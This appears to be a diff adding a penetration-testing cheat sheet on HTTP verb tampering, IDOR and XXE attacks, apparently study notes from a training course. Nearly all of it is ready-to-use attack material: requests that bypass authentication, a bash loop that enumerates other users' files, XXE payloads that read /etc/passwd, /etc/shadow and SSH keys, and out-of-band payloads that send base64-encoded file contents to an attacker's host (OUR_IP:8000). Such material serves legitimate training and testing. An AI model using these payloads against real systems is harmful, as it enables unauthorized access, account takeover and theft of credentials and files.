@@ -1,0 +1,190 @@
+==================================================================
+WEB ATTACKS -- CHEAT SHEET
+HTTP Verb Tampering  |  IDOR  |  XXE
+==================================================================
+
+
+##################################################################
+# 1. HTTP VERB TAMPERING
+##################################################################
+
+# --- Bypassing Basic Authentication ---
+# If GET /admin returns 401, try other methods:
+
+HEAD /admin/ HTTP/1.1          # Often skipped in auth config
+OPTIONS /admin/ HTTP/1.1       # Shows accepted methods
+POST /admin/ HTTP/1.1          # Sometimes not restricted
+PUT /admin/ HTTP/1.1
+PATCH /admin/ HTTP/1.1
+DELETE /admin/ HTTP/1.1
+
+# In Burp Repeater: right-click > Change request method
+# Or type the method manually in the request line
+
+# --- Bypassing Security Filters ---
+# If a WAF/filter only checks POST body params:
+GET /search?term=<script>alert(1)</script> HTTP/1.1
+# Same param via GET bypasses the POST-only filter
+
+# Config notes:
+# Apache:  LimitExcept GET POST { ... }  -> anything else unrestricted
+# Nginx:   limit_except GET { ... }
+# Tomcat:  http-method-omission in web.xml
+# Rule: any method NOT explicitly restricted inherits no restrictions
+
+
+##################################################################
+# 2. IDOR -- FINDING & EXPLOITING
+##################################################################
+
+# --- Where to look ---
+GET /profile?user_id=1337          # URL parameter -- change to other user
+POST body: id=1337                 # Form submission parameter
+GET /api/v1/users/1337             # REST API endpoint
+Cookie: user_id=1337               # Occasionally in cookies
+X-User-Id: 1337                    # Custom headers
+
+# --- Mass enumeration (bash) ---
+for i in $(seq 1 100); do
+    echo "UID=$i: $(curl -s http://target/documents.php?uid=$i | grep -oP "filename='.*?'")"
+done
+
+# With Burp Intruder:
+# Mark §1337§ as the injection point -> Payload: Numbers 1-500 -> Attack
+
+# --- Encoded references ---
+# If the reference looks like base64/MD5, decode it first:
+echo 'Y29udHJhY3RfOTAucGRm' | base64 -d
+# -> contract_90.pdf
+
+echo 'contract_91.pdf' | base64
+# -> Y29udHJhY3RfOTEucGRm   -- use this as the new reference
+
+# MD5 hashes -- compute locally:
+echo -n 'contract_91.pdf' | md5sum
+
+# --- IDOR in REST APIs ---
+GET    /api/v1/profile/1   -> read another user's profile
+PUT    /api/v1/profile/1   -> modify another user's data
+DELETE /api/v1/profile/1   -> delete another user
+
+# Apps often protect GET but forget PUT/PATCH/DELETE
+# Always test write operations on IDs that belong to other users
+
+# --- Chaining IDORs ---
+# Read IDOR (get user's email) + Write IDOR (change password with that email)
+# = full account takeover
+# Each primitive alone = low/medium; chained = critical
+
+
+##################################################################
+# 3. XXE -- XML EXTERNAL ENTITY
+##################################################################
+
+# --- Basic file read ---
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE email [
+  <!ENTITY xxe SYSTEM "file:///etc/passwd">
+]>
+<root>
+  <email>&xxe;</email>
+</root>
+# File content replaces &xxe; in the response
+
+# --- PHP source code (base64 filter avoids XML special char issues) ---
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE email [
+  <!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=index.php">
+]>
+<root><email>&xxe;</email></root>
+# Decode locally:
+echo 'BASE64STRING' | base64 -d
+
+# Other useful file paths to try:
+# /etc/passwd  /etc/hosts  /etc/shadow (needs root)
+# /proc/self/environ  /var/www/html/config.php  ~/.ssh/id_rsa
+
+# --- CDATA bypass (file contains < > & that break XML) ---
+# Step 1: create xxe.dtd and host it
+cat > xxe.dtd << 'EOF'
+<!ENTITY joined "%begin;%file;%end;">
+EOF
+python3 -m http.server 8000
+
+# Step 2: inject
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE email [
+  <!ENTITY % begin "<![CDATA[">
+  <!ENTITY % file SYSTEM "file:///var/www/html/submitDetails.php">
+  <!ENTITY % end "]]>">
+  <!ENTITY % xxe SYSTEM "http://OUR_IP:8000/xxe.dtd">
+  %xxe;
+]>
+<root><email>&joined;</email></root>
+# CDATA wraps the file content -- special chars don't break the parser
+
+# --- Error-based XXE (no output but errors visible) ---
+# Step 1: xxe.dtd on your server
+<!ENTITY % file SYSTEM "file:///etc/hosts">
+<!ENTITY % error "<!ENTITY content SYSTEM '%nonExistingEntity;/%file;'>">
+
+# Step 2: inject
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE email [
+  <!ENTITY % remote SYSTEM "http://OUR_IP:8000/xxe.dtd">
+  %remote;
+  %error;
+]>
+<root><email>test</email></root>
+# Parser error message reveals the file content
+
+# --- Blind OOB exfiltration (no output AND no errors) ---
+# Step 1: xxe.dtd on your server
+<!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">
+<!ENTITY % oob "<!ENTITY content SYSTEM 'http://OUR_IP:8000/?content=%file;'>">
+
+# Step 2: inject
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE email [
+  <!ENTITY % remote SYSTEM "http://OUR_IP:8000/xxe.dtd">
+  %remote;
+  %oob;
+]>
+<root>&content;</root>
+
+# Step 3: catch on your server
+php -S 0.0.0.0:8000
+# Log shows: GET /?content=BASE64_ENCODED_FILE_CONTENT
+# Decode: echo 'BASE64' | base64 -d
+
+# --- Automated XXE -- XXEinjector ---
+git clone https://github.com/enjoiz/XXEinjector.git
+# In request.txt, put XXEINJECT where the XML payload goes
+ruby XXEinjector.rb --host=OUR_IP --httpport=8000 --file=request.txt \
+  --path=/etc/passwd --oob=http --phpfilter
+# --phpfilter applies base64 filter automatically
+
+
+##################################################################
+# DECISION GUIDE
+##################################################################
+
+Verb Tampering:
+  Auth bypass -> try HEAD / OPTIONS / PUT on the protected page
+  Filter bypass -> send the blocked param via GET if filter is POST-only
+
+IDOR:
+  Found a numeric ID in URL/body/API -> test other values
+  ID looks encoded -> decode, modify, re-encode
+  GET is restricted but writes aren't -> test PUT/DELETE on other users
+  Chain: read IDOR + write IDOR -> account takeover
+
+XXE:
+  App accepts XML -> test basic SYSTEM entity file read
+  File has < > & -> use CDATA bypass with external DTD
+  No output in response -> try error-based (inject into nonexistent entity path)
+  No output AND no errors -> blind OOB with parameter entities to your server
+
+==================================================================
+END OF CHEAT SHEET
+==================================================================
